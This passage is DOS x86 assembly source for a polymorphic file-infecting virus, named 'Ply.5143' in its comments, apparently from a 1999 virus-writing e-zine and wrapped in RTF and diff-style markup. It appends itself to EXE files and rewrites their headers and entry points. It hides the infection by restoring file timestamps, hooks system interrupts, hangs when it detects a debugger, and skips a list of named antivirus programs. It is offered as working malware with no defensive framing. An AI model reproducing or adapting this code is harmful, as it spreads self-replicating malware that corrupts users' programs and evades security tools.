+\par \tab      stosw\tab \tab \tab  ; Set interrupt offset 2ah
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     ax,bx\tab \tab  ; AX = segment of interrupt 2ah
+\par \tab      nop
+\par \tab      stosw\tab \tab \tab  ; Set inerrupt segment 2ah
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     es,ax\tab \tab  ; ES =  "      "
+\par \tab      nop
+\par 
+\par \tab      pop     ax \tab \tab  ; Load AX from stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of interrupt 24h
+\par \tab      nop
+\par \tab      pop     dx \tab \tab  ; Load DX from stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     ax,2524h\tab \tab  ; Set interrupt vector 24h
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     ds,ax\tab \tab  ; DS =  "      "
+\par \tab      nop
+\par 
+\par \tab      pop     ax \tab \tab  ; Load AX from stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     ds,ax\tab \tab  ; DS = segment of disk transfer area
+\par \tab      nop
+\par \tab      pop     dx \tab \tab  ; Load DX from stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     ax,(1a00h+2020h)\tab  ; Set disk transfer area address
+\par \tab      sub     ax,2020h
+\par \tab      mov     dx,80h\tab \tab  ; DX = offset of default disk tran...
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     ds,ax\tab \tab  ; DS =  "      "
+\par \tab      nop
+\par 
+\par \tab      jmp     virus_exit
+\par examine_name:
+\par \tab      mov     al,'V'
+\par \tab      nop
+\par \tab      mov     [bx+02h],al\tab  ; Correct the file specification
+\par 
+\par \tab      push    di \tab \tab  ; Save DI at stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      lea     si,table_begin\tab  ; SI = offset of table_begin
+\par \tab      add     si,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      lea     di,filename\tab  ; DI = offset of filename
+\par \tab      add     di,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par next_name:
+\par \tab      mov     bx,si\tab \tab  ; BX = offset within table
+\par \tab      nop
+\par \tab      lodsb\tab \tab \tab  ; AL = size of filename
+\par \tab      nop
+\par \tab      nop
+\par \tab      cmp     al,00h\tab \tab  ; End of table?
+\par \tab      nop
+\par \tab      je      open_file\tab \tab  ; Equal? Jump to open_file
+\par \tab      nop
+\par 
+\par \tab      mov     ah,00h\tab \tab  ; AX = size of filename
+\par \tab      nop
+\par \tab      mov     cx,ax\tab \tab  ; CX =  "   "     "
+\par \tab      nop
+\par \tab      add     bx,cx\tab \tab  ; BX = offset of next filename
+\par \tab      nop
+\par \tab      inc     bx \tab \tab  ; BX =   "    "   "      "
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      push    di \tab \tab  ; Save DI at stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      rep     cmpsb\tab \tab  ; Compare filename with filname in...
+\par \tab      nop
+\par \tab      pop     di \tab \tab  ; Load DI from stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      je      jmp_fnd_nxt\tab  ; Equal? Jump to jmp_fnd_nxt
+\par \tab      nop
+\par 
+\par \tab      mov     si,bx\tab \tab  ; SI = offset of next filename
+\par \tab      nop
+\par 
+\par \tab      jmp     next_name
+\par \tab      nop
+\par jmp_fnd_nxt:
+\par \tab      pop     di \tab \tab  ; Load DI from stack
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      jmp     find_next
+\par open_file:
+\par \tab      pop     di \tab \tab  ; Load DI from stack
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      lea     si,file_header\tab  ; SI = offset of file_header
+\par \tab      add     si,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par 
+\par \tab      mov     ax,3d00h\tab \tab  ; Open file (read)
+\par \tab      lea     dx,filename\tab  ; DX = offset of filename
+\par \tab      add     dx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par \tab      mov     bx,ax\tab \tab  ; BX = file handle
+\par \tab      nop
+\par 
+\par \tab      mov     ah,3fh\tab \tab  ; Read from file
+\par \tab      nop
+\par \tab      mov     dx,si\tab \tab  ; DX = offset of file_header
+\par \tab      nop
+\par \tab      mov     cx,1ah\tab \tab  ; Read twenty-six bytes
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ah,3eh\tab \tab  ; Close file
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,('ZM'+2020h)     ; EXE signature
+\par \tab      sub     ax,2020h
+\par \tab      cmp     [si],ax\tab \tab  ; Found EXE signature?
+\par \tab      nop
+\par \tab      je      examine_file\tab  ; Equal? Jump to examine_file
+\par \tab      nop
+\par 
+\par \tab      xchg    ah,al\tab \tab  ; Exchange EXE signature
+\par \tab      nop
+\par \tab      cmp     [si],ax\tab \tab  ; Found EXE signature?
+\par \tab      nop
+\par \tab      je      examine_file\tab  ; Equal? Jump to examine_file
+\par \tab      nop
+\par jmp_fnd_nxt_:
+\par \tab      jmp     find_next
+\par examine_file:
+\par \tab      mov     ax,2020h
+\par \tab      cmp     [si+12h],ax\tab  ; Already infected?
+\par \tab      je      jmp_fnd_nxt_\tab  ; Equal? Jump to jmp_fnd_nxt_
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(4301h-2020h)\tab  ; Set file attributes
+\par \tab      add     ax,2020h
+\par \tab      xor     cx,cx\tab \tab  ; CX = new file attributes
+\par \tab      nop
+\par \tab      lea     dx,filename\tab  ; DX = offset of filename
+\par \tab      add     dx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(3d02h-2020h)\tab  ; Open file (read/write)
+\par \tab      add     ax,2020h
+\par \tab      lea     dx,filename\tab  ; DX = offset of filename
+\par \tab      add     dx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par \tab      mov     bx,ax\tab \tab  ; BX = file handle
+\par \tab      nop
+\par 
+\par \tab      mov     ax,4202h\tab \tab  ; Set current file position (EOF)
+\par \tab      xor     cx,cx\tab \tab  ; Zero CX
+\par \tab      nop
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(4000h-2020h)\tab  ; Write to file
+\par \tab      add     ax,2020h
+\par \tab      mov     cx,(code_end-code_begin)
+\par \tab      lea     dx,code_begin\tab  ; DX = offset of code_begin
+\par \tab      add     dx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,[si+08h]\tab  ; AX = header size in paragraphs
+\par \tab      mov     cl,04h\tab \tab  ; Multiply by paragraphs
+\par \tab      nop
+\par \tab      shl     ax,cl\tab \tab  ; AX = header size
+\par \tab      nop
+\par \tab      push    bx \tab \tab  ; Save BX at stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      xchg    ax,bx\tab \tab  ; BX = header size
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      mov     ax,[di+1ah]\tab  ; AX = low-order word of filesize
+\par \tab      mov     dx,[di+1ch]\tab  ; DX = high-order word of filesize
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      push    dx \tab \tab  ; Save DX at stack
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      sub     ax,bx\tab \tab  ; Subtract header size from filesize
+\par \tab      nop
+\par \tab      sbb     dx,00h\tab \tab  ; Convert to 32-bit
+\par \tab      mov     cx,10h
+\par \tab      div     cx \tab \tab  ; Divide by paragraphs
+\par \tab      nop
+\par \tab      mov     cx,dx\tab \tab  ; CX = low-order word of filesize ...
+\par \tab      nop
+\par \tab      lea     bx,entry_point-100h ; BX = offset of entry_point
+\par \tab      add     dx,bx\tab \tab  ; Add offset of entry_point to low...
+\par \tab      nop
+\par \tab      mov     [si+14h],dx\tab  ; Store instruction pointer
+\par \tab      mov     [si+16h],ax\tab  ; Store code segment
+\par 
+\par \tab      lea     bx,delta_offset\tab  ; BX = offset of delta_offset
+\par \tab      add     bx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      mov     [bx],cx\tab \tab  ; Store delta offset
+\par \tab      nop
+\par 
+\par \tab      inc     ax \tab \tab  ; Increase AX
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     [si+0eh],ax\tab  ; Store stack segment
+\par 
+\par \tab      mov     dx,cx\tab \tab  ; DX = low-order word of filesize ...
+\par \tab      nop
+\par \tab      mov     ax,(code_end-code_begin+0c0h)
+\par \tab      add     dx,ax\tab \tab  ; DX = stack pointer
+\par \tab      nop
+\par \tab      mov     ax,1111111111111110b
+\par \tab      and     dx,ax\tab \tab  ; DX =   "      "
+\par \tab      nop
+\par \tab      mov     [si+10h],dx\tab  ; Store stack pointer
+\par 
+\par \tab      mov     ax,2020h\tab \tab  ; AX = infection mark
+\par \tab      mov     [si+12h],ax\tab  ; Store infection mark
+\par 
+\par \tab      pop     dx \tab \tab  ; Load DX from stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      pop     ax \tab \tab  ; Load AX from stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      add     ax,(code_end-code_begin)
+\par \tab      adc     dx,00h\tab \tab  ; Convert to 32-bit
+\par 
+\par \tab      mov     cl,09h
+\par \tab      nop
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      shr     ax,cl\tab \tab  ; Multiply by pages
+\par \tab      nop
+\par \tab      ror     dx,cl\tab \tab  ;     "    "    "
+\par \tab      nop
+\par \tab      stc\tab \tab \tab  ; Set carry flag
+\par \tab      nop
+\par \tab      nop
+\par \tab      adc     dx,ax\tab \tab  ; DX = total number of 512-bytes p...
+\par \tab      nop
+\par \tab      pop     ax \tab \tab  ; Load AX from stack
+\par \tab      nop
+\par \tab      nop
+\par \tab      and     ah,00000001b
+\par \tab      mov     [si+04h],dx\tab  ; Store totalt number of 512-bytes...
+\par \tab      mov     [si+02h],ax\tab  ; Number of bytes in last 512-byte...
+\par \tab      pop     bx \tab \tab  ; Load BX from stack
+\par \tab      nop
+\par \tab      nop
+\par 
+\par \tab      mov     ax,4201h\tab \tab  ; Set current file position (CFP)
+\par \tab      mov     cx,-01h
+\par \tab      mov     dx,-(code_end-delta_offset)
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(4000h-2020h)\tab  ; Write to file
+\par \tab      add     ax,2020h
+\par \tab      mov     cx,02h\tab \tab  ; Write two bytes
+\par \tab      lea     dx,delta_offset\tab  ; DX = offset of delta_offset
+\par \tab      add     dx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,4200h\tab \tab  ; Set current file position (SOF)
+\par \tab      xor     cx,cx\tab \tab  ; Zero CX
+\par \tab      nop
+\par \tab      xor     dx,dx\tab \tab  ; Zero DX
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(4000h-2020h)\tab  ; Write to file
+\par \tab      add     ax,2020h
+\par \tab      mov     cx,1ah\tab \tab  ; Write twenty-six bytes
+\par \tab      mov     dx,si\tab \tab  ; DX = offset of file_header
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(5701h-2020h)\tab  ; Set file's date and time
+\par \tab      add     ax,2020h
+\par \tab      mov     cx,[di+16h]\tab  ; CX = file time
+\par \tab      mov     dx,[di+18h]\tab  ; DX = file date
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ah,3eh\tab \tab  ; Close file
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(4301h-2020h)\tab  ; Set file attributes
+\par \tab      add     ax,2020h
+\par \tab      mov     ch,00h\tab \tab  ; Zero CH
+\par \tab      nop
+\par \tab      mov     cl,[di+15h]\tab  ; CL = file attribute
+\par \tab      lea     dx,filename\tab  ; DX = offset of filename
+\par \tab      add     dx,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      jmp     find_next
+\par virus_exit:
+\par \tab      mov     ax,1202h\tab \tab  ; Get interrupt address
+\par \tab      mov     dx,24h\tab \tab  ; Get interrupt address of interru...
+\par \tab      call    int2f_simula
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     es,ax\tab \tab  ; ES =  "      "
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(24h*04h)\tab  ; AX = offset of interrupt vector 24h
+\par \tab      cmp     bx,ax\tab \tab  ; Debugging?
+\par \tab      nop
+\par \tab      je      virus_exit_\tab  ; No debugging? Jump to virus_exit_
+\par \tab      nop
+\par 
+\par \tab      mov     ax,3500h\tab \tab  ; Get interrupt vector 00h
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      lea     si,int01_off\tab  ; SI = offset of int01_off
+\par \tab      add     si,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par \tab      lodsw\tab \tab \tab  ; AX = offset of interrupt 01h
+\par \tab      nop
+\par \tab      nop
+\par \tab      mov     dx,ax\tab \tab  ; DX =   "    "      "      "
+\par \tab      nop
+\par 
+\par \tab      mov     ax,es\tab \tab  ; AX = segment of interrupt 00h
+\par \tab      nop
+\par \tab      mov     ds,ax\tab \tab  ; DS =    "    "      "      "
+\par \tab      nop
+\par 
+\par \tab      mov     ax,(2501h-2020h)\tab  ; Set interrupt vector 01h
+\par \tab      add     ax,2020h
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      mov     ax,cs\tab \tab  ; AX = code segment
+\par \tab      nop
+\par \tab      mov     ds,ax\tab \tab  ; DS =  "      "
+\par \tab      nop
+\par \tab      mov     es,ax\tab \tab  ; ES =  "      "
+\par \tab      nop
+\par eternal_loop:
+\par \tab      jmp     eternal_loop
+\par \tab      nop
+\par virus_exit_:
+\par \tab      mov     ah,62h\tab \tab  ; Get current PSP address
+\par \tab      nop
+\par \tab      int     21h
+\par \tab      nop
+\par \tab      mov     es,bx\tab \tab  ; ES = segment of PSP for current ...
+\par \tab      nop
+\par 
+\par \tab      mov     cx,bx\tab \tab  ; CX =    "    "   "   "     "     "
+\par \tab      nop
+\par \tab      add     cx,10h\tab \tab  ; CX = segment of beginning of code
+\par 
+\par \tab      lea     si,instruct_ptr\tab  ; SI = offset of instruct_ptr
+\par \tab      add     si,bp\tab \tab  ; Add delta offset
+\par \tab      nop
+\par 
+\par \tab      add     [si+02h],cx\tab  ; Add segment of beginning of code...
+\par \tab      add     cx,[si+04h]\tab  ; Add original stack segment to se...
+\par 
+\par \tab      cli\tab \tab \tab  ; Clear interrupt-enable flag
+\par \tab      nop
+\par \tab      nop
+\par \tab      xor     ax,ax\tab \tab  ; Zero AX
+\par \tab      nop
+\par poly_end:
+\par \tab      mov     sp,[si+06h]\tab  ; SP = stack pointer
+\par \tab      mov     ss,cx\tab \tab  ; SS = stack segment
+\par \tab      sti\tab \tab \tab  ; Set interrupt-enable flag
+\par 
+\par \tab      push    ax \tab \tab  ; Save AX at stack
+\par 
+\par \tab      mov     ds,bx\tab \tab  ; DS = segment of PSP for current ...
+\par 
+\par \tab      db      0eah\tab \tab  ; JMP imm32 (opcode 0eah)
+\par instruct_ptr dw      ?\tab \tab \tab  ; Instruction pointer
+\par code_seg     dw      ?\tab \tab \tab  ; Code segment
+\par 
+\par stack_seg    dw      ?\tab \tab \tab  ; Stack segment
+\par stack_ptr    dw      ?\tab \tab \tab  ; Stack pointer
+\par 
+\par int24_virus  proc    near\tab \tab  ; Interrupt 24h of Ply.5143
+\par \tab      mov     al,03h\tab \tab  ; Fail system call in progress
+\par 
+\par int01_virus  proc    near\tab \tab  ; Interrupt 01h of Ply.5143
+\par int2a_virus  proc    near\tab \tab  ; Interrupt 2ah of Ply.5143
+\par \tab      iret\tab \tab \tab  ; Interrupt return!
+\par \tab      endp
+\par \tab      endp
+\par \tab      endp
+\par 
+\par int2f_simula proc    near\tab \tab  ; Simulate interrupt 21h
+\par \tab      push    dx \tab \tab  ; Load DX from stack
+\par 
+\par \tab      pushf
+\par \tab      db      9ah\tab \tab  ; CALL imm32 (opcode 9ah)
+\par int2f_addr   dd      ?\tab \tab \tab  ; Address of interrupt 2fh
+\par 
+\par \tab      pop     dx \tab \tab  ; Load DX from stack
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par int21_simula proc    near\tab \tab  ; Simulate interrupt 21h
+\par \tab      segcs\tab \tab \tab  ; Code segment as source segment
+\par \tab      int     21h
+\par \tab      nop
+\par 
+\par \tab      ret\tab \tab \tab  ; Return!
+\par \tab      endp
+\par 
+\par \tab      db      00h
+\par int01_off    dw      ?\tab \tab \tab  ; Offset of interrupt 01h
+\par \tab      db      00h
+\par entry_point:
+\par \tab      jmp     code_begin
+\par 
+\par file_specifi db      '*.VXE',00h         ; File specification
+\par file_header  dw      0ah dup(?),00h,0fff0h,?
+\par \tab      db      00h
+\par poly_buffer  db      03h dup(?) \tab  ; Polymorphic buffer
+\par table_begin  db      04h,'AVP.'          ; AntiViral Toolkit Pro
+\par \tab      db      08h,'AVPLITE.'      ; AVPLite
+\par \tab      db      06h,'AVPVE.'        ; AVP Virus Encyclopedia
+\par \tab      db      06h,'EICAR.'        ; EICAR-ANTIVIRUS-TEST-FILE
+\par \tab      db      07h,'EMM386.'       ; Microsoft expanded memory manage...
+\par \tab      db      07h,'F-PROT.'       ; F-PROT
+\par \tab      db      06h,'FV386.'
+\par \tab      db      05h,'FV86.'
+\par \tab      db      05h,'MSAV.'         ; Microsoft Anti-Virus
+\par \tab      db      09h,'MVTOOL10.'
+\par \tab      db      05h,'SCAN.'         ; McAfee ViruScan
+\par \tab      db      07h,'TBSCAN.'       ; Thunderbyte virus detector
+\par \tab      db      05h,'TBAV.'         ; Thunderbyte menu
+\par \tab      db      08h,'TBCHECK.'      ; TbCheck, Resident integrity checker
+\par \tab      db      08h,'TBCLEAN.'      ; Thunderbyte clean utility
+\par \tab      db      07h,'TBDISK.'       ; TbDisk, Disk guard
+\par \tab      db      09h,'TBDRIVER.'     ; TbDriver, TBAV TSR utilities
+\par \tab      db      07h,'TBFILE.'       ; TbFile, software guard
+\par \tab      db      09h,'TBGENSIG.'     ; TbGenSig, signature file compiler
+\par \tab      db      06h,'TBKEY.'        ; TbKey
+\par \tab      db      06h,'TBLOG.'        ; TbLog, TBAV automatic log utility
+\par \tab      db      06h,'TBMEM.'        ; TbMem, Memory guard
+\par \tab      db      08h,'TBSETUP.'      ; Thunderbyte software setup
+\par \tab      db      08h,'TBSCANX.'      ; TbScanX resident virus scanner
+\par \tab      db      07h,'TBUTIL.'       ; TbUtil
+\par \tab      db      09h,'VALIDATE.'     ; VALIDATE
+\par \tab      db      08h,'VIRSTOP.'      ; VIRSTOP
+\par \tab      db      05h,'VPIC.'         ; Picture file viewer
+\par \tab      db      06h,'VSAFE.'        ; VSafe
+\par \tab      db      00h
+\par table_end:
+\par \tab      db      00h
+\par _ncdtree     db      '\\NCDTREE',00h
+\par poly_blocks  db       (poly_end-poly_begin)/03h dup(90h,90h,04h dup(?))
+\par code_end:
+\par dta:
+\par \tab      db      15h dup(?) \tab  ; Used by DOS for find next-process
+\par file_attr    db      ?\tab \tab \tab  ; File attribute
+\par file_time    dw      ?\tab \tab \tab  ; File time
+\par file_date    dw      ?\tab \tab \tab  ; File date
+\par filesize     dd      ?\tab \tab \tab  ; Filesize
+\par filename     db      0dh dup(?) \tab  ; Filename
+\par data_end:
+\par 
+\par end\tab      code_begin
+\par =-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+\par }
+ 
